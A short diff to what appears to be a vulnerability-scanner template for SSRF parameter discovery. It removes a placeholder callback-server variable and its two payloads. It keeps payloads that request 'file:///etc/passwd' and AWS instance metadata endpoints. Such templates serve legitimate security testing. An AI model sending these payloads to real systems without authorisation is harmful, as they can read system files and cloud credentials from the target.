@@ -20,9 +20,6 @@ tags:
   - parameter-discovery
   - cloud
 
-variables:
-  collaborator: "your-callback-server.com"
-
 requests:
   - method: GET
     path:
@@ -46,8 +43,6 @@ requests:
     attack: batteringram
     payloads:
       payload:
-        - "http://{{collaborator}}/ssrf-test"
-        - "https://{{collaborator}}/ssrf-test"
         - "file:///etc/passwd"
         - "http://169.254.169.254/latest/meta-data"
         - "http://169.254.169.254/latest/meta-data/ami-id"
